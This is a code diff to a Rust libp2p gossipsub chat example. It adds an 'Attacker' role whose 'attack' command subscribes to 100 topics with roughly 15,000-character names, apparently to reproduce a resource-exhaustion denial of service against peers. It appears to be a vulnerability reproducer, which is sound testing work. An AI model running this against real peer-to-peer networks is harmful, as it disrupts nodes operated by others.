@@ -5,8 +5,13 @@ use std::{
     time::Duration,
 };
 
+use crate::Role::Attacker;
+use clap::{Parser, ValueEnum};
 use futures::stream::StreamExt;
-use libp2p::gossipsub::{Sha256Topic, Topic};
+use gossipsub::Behaviour;
+use libp2p::gossipsub::{
+    AllowAllSubscriptionFilter, IdentTopic, IdentityTransform, Sha256Topic, Topic,
+};
 use libp2p::{
     Swarm, SwarmBuilder, gossipsub, mdns, noise,
     swarm::{NetworkBehaviour, SwarmEvent},
@@ -18,7 +23,7 @@ use tracing_subscriber::EnvFilter;
 // A custom network behaviour combining GossipSub and mDNS.
 #[derive(NetworkBehaviour)]
 struct MyBehaviour {
-    gossipsub: gossipsub::Behaviour,
+    gossipsub: Behaviour<IdentityTransform, AllowAllSubscriptionFilter>,
     mdns: mdns::tokio::Behaviour,
 }
 
@@ -34,11 +39,30 @@ fn create_or_subscribe(swarm: &mut Swarm<MyBehaviour>, topic: &str) -> bool {
     }
 }
 
+#[derive(Parser)]
+struct Cli {
+    #[arg(long, value_enum)]
+    role: Role,
+}
+
+#[derive(Clone, ValueEnum, PartialEq, Debug)]
+enum Role {
+    Attacker,
+    Regular,
+}
+
 #[tokio::main]
 async fn main() -> Result<(), Box<dyn Error>> {
+    let args = Cli::parse();
+
     let _ = tracing_subscriber::fmt()
         .with_env_filter(EnvFilter::from_default_env())
         .try_init();
+
+    tracing::info!(role=?args.role, pid=std::process::id());
+
+    // Large enough to cause trouble
+    let long_name = "si".repeat(7_500);
 
     let mut swarm = libp2p::SwarmBuilder::with_new_identity()
         .with_tokio()
@@ -66,7 +90,7 @@ async fn main() -> Result<(), Box<dyn Error>> {
                 .map_err(io::Error::other)?; // Temporary hack because `build` does not return a proper `std::error::Error`.
 
             // build a gossipsub network behaviour
-            let gossipsub = gossipsub::Behaviour::new(
+            let gossipsub = Behaviour::new(
                 gossipsub::MessageAuthenticity::Signed(key.clone()),
                 gossipsub_config,
             )?;
@@ -108,6 +132,23 @@ async fn main() -> Result<(), Box<dyn Error>> {
                                     println!("Connected peers:");
                                     println!("Peer: {}", p.0);
                                     println!("Topics: {:?}", p.1)
+                                }
+                            }
+                            "attack" => {
+                                if args.role == Attacker {
+                                    for i in 0..100 {
+                                        let topic = &IdentTopic::new(format!("{i}-{long_name}"));
+                                        match swarm.behaviour_mut().gossipsub.subscribe(topic) {
+                                            Ok(_result) => {
+                                                println!("Topic subscription request sent, topic: {}", topic)
+                                            }
+                                            Err(e) => {
+                                                println!("Error sending topic subscription: {e}");
+                                            }
+                                        }
+                                    }
+                                } else {
+                                    println!("You're not an attacker.")
                                 }
                             }
                             _ => {
